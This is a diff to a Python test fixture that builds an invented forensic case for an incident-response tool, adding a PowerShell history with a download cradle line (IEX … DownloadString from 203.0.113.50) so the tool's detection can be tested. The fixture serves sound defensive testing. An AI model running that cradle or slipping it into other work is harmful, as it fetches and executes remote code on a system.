@@ -10,16 +10,17 @@ writes into an empty folder (or a new one):
 Every name, account and address is invented: `example.local`, `jdoe`, private
 ranges for the organisation and the RFC 5737 documentation ranges for the
 internet. Only artifacts read by the engine's own Python are included, so the run
-needs none of the downloaded tools: what `aeng setup` fetches is absent in CI. (A
-`Users` folder would start the LNK, Jump List and RECmd parsers, and with no tool
-each of them ends in an error.)
+needs none of the downloaded tools: what `aeng setup` fetches is absent in CI.
+HOST-02's `Users` folder holds no .lnk, Jump List or NTUSER.DAT, so the parsers
+whose tool reads those are skipped, not in error, with no tool installed (AE-136).
 
 The story is small and every part of it lands in a table a test can name: an SSH
 brute force on HOST-01 that ends in a login (`art_log_auth`, the lateral graph), a
 scanner in its access log (`art_web_access`, `alert_web`, `web_metrics.html`), a
 download, a run and a history wipe in root's shell history (`art_shell_history`),
-a second UID 0 account (`art_users`), and a hidden scheduled task on HOST-02
-running a program from a staging folder (`art_tasks`).
+a second UID 0 account (`art_users`), and on HOST-02 a hidden scheduled task
+running a program from a staging folder (`art_tasks`) and a download cradle in
+jdoe's PowerShell history (`art_consolehost`).
 
 `tests/test_end_to_end.py` builds it in a temporary folder and runs `aeng run` over it.
 """
@@ -64,6 +65,12 @@ _JDOE_HISTORY = """\
 sudo systemctl status apache2
 tail -n 50 /var/log/apache2/access.log
 """
+
+_PS_HISTORY = (
+    "Get-ChildItem C:\\Users\\jdoe\\Documents\n"
+    "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.50/a.ps1')\n"
+    "Get-Process\n"
+)
 
 _TASK = r"""<?xml version="1.0" encoding="UTF-16"?>
 <Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
@@ -148,6 +155,10 @@ def build(case: Path) -> Path:
     tasks.mkdir(parents=True)
     # As Windows writes them: UTF-16 with a byte order mark, CRLF.
     (tasks / "Updater").write_bytes(_TASK.replace("\n", "\r\n").encode("utf-16"))
+    psrl = (case / f"{WINDOWS_HOST}_kape" / "C" / "Users" / "jdoe" / "AppData" / "Roaming"
+            / "Microsoft" / "Windows" / "PowerShell" / "PSReadLine")
+    psrl.mkdir(parents=True)
+    (psrl / "ConsoleHost_history.txt").write_bytes(_PS_HISTORY.replace("\n", "\r\n").encode())
     return case
 
 
